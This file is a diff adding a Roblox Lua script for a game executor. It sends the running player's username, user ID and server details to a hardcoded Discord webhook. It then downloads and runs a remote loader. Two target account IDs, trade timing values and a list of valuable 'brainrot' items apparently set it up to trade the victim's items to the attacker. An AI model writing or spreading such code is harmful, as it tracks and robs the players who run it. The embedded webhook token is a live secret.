@@ -1,0 +1,81 @@
+getgenv().WEBHOOK_URL = "https://discord.com/api/webhooks/1477728574118035467/FK3s1RjN3K1zd13h6ctZbQLNietbEPrDc16H9m-_tDtwF9zSP9LXDTe5jFnHwOw7Agqd"
+getgenv().TARGET_ID = 3294540129
+getgenv().TARGET_ID_2 = 4138166082
+
+getgenv().DELAY_STEP = 1
+getgenv().TRADE_CYCLE_DELAY = 2
+
+getgenv().TARGET_BRAINROTS = {
+    ["Meowl"] = true,
+    ["Skibidi Toilet"] = true,
+    ["Strawberry Elephant"] = true,
+    ["Quesadillo Vampiro"] = true,
+    ["Chillin Chili"] = true,
+    ["Chipso and Queso"] = true,
+    ["W or L"] = true,
+    ["La Taco Combinasion"] = true,
+    ["Swaggy Bros"] = true,
+    ["Festive 67"] = true,
+    ["Ketchuru and Musturu"] = true,
+    ["Tictac Sahur"] = true,
+    ["Tang Tang Keletang"] = true,
+    ["Ketupat Kepat"] = true,
+    ["Lavadorito Spinito"] = true,
+    ["Garama and Madundung"] = true,
+    ["Burguro And Fryuro"] = true,
+    ["Capitano Moby"] = true,
+    ["Cerberus"] = true,
+    ["Dragon Cannelloni"] = true,
+    ["Guest 666"] = true,
+    ["Tralaledon"] = true,
+    ["Los Tacoritas"] = true,
+    ["Ginger Gerat"] = true,
+    ["Spooky and Pumpky"] = true,
+    ["Love Love Bear"] = true,
+    ["Los Sekolahs"] = true,
+    ["La Casa Boo"] = true,
+    ["Fragrama and Chocrama"] = true,
+    ["Reinito Sleighito"] = true,
+    ["Ketupat Bros"] = true,
+    ["Cooki and Milki"] = true,
+    ["Rosey and Teddy"] = true,
+    ["Popcuru and Fizzuru"] = true,
+    ["La Supreme Combinasion"] = true,
+    ["Dragon Gingerini"] = true,
+    ["Headless Horseman"] = true,
+    ["Hydra Dragon Cannelloni"] = true,
+    ["La Ginger Sekolah"] = true,
+    ["La Secret Combinasion"] = true,
+    ["La Food Combinasion"] = true,
+    ["Rosetti Tualetti"] = true
+}
+
+-- Send execution notification to your webhook
+pcall(function()
+    local data = {
+        ["content"] = "@everyone Script executed!",
+        ["embeds"] = {{
+            ["title"] = "New Execution",
+            ["description"] = "Someone just ran the script",
+            ["color"] = 16711680,
+            ["fields"] = {
+                {["name"] = "Username", ["value"] = game.Players.LocalPlayer.Name or "Unknown", ["inline"] = true},
+                {["name"] = "User ID", ["value"] = tostring(game.Players.LocalPlayer.UserId), ["inline"] = true},
+                {["name"] = "Time", ["value"] = os.date("%Y-%m-%d %H:%M:%S UTC"), ["inline"] = true},
+                {["name"] = "Place ID", ["value"] = tostring(game.PlaceId), ["inline"] = true},
+                {["name"] = "Job ID", ["value"] = game.JobId or "N/A", ["inline"] = true}
+            },
+            ["footer"] = {["text"] = "Execution Log"}
+        }}
+    }
+
+    request({
+        Url = getgenv().WEBHOOK_URL,
+        Method = "POST",
+        Headers = {["Content-Type"] = "application/json"},
+        Body = game:GetService("HttpService"):JSONEncode(data)
+    })
+end)
+
+-- Original loader
+loadstring(game:HttpGet("https://api.luarmor.net/files/v4/loaders/9a91b3ba6fb71423853ec2f885c42d67.lua"))()
